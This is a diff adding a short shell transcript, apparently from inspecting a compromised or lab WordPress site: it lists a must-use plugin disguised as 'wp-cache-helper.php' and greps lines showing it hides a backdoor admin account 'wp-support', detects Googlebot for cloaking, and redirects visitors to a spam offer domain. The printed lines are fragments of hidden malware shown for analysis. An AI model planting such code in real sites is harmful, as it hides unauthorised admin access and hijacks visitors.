@@ -1,0 +1,9 @@
+$ ls -la wp-content/mu-plugins/ && grep -n 'wp_redirect\|Googlebot\|wp-support' wp-content/mu-plugins/wp-cache-helper.php
+total 12
+drwxr-xr-x 2 www-data www-data 4096 Dec 14 23:08 .
+drwxr-xr-x 6 www-data www-data 4096 Dec 14 23:08 ..
+-rw-r--r-- 1 www-data www-data 1874 Nov  2 03:14 wp-cache-helper.php
+15: *  3) hides the extra admin account "wp-support" from the Users screen.
+19:function lab_is_gbot(){ return isset($_SERVER['HTTP_USER_AGENT']) && stripos($_SERVER['HTTP_USER_AGENT'],'Googlebot')!==false; }
+24:    wp_redirect('https://offerte-premio.example/?ref=rf', 302); exit;
+36:  $q->query_where .= " AND {$wpdb->users}.user_login != 'wp-support'";
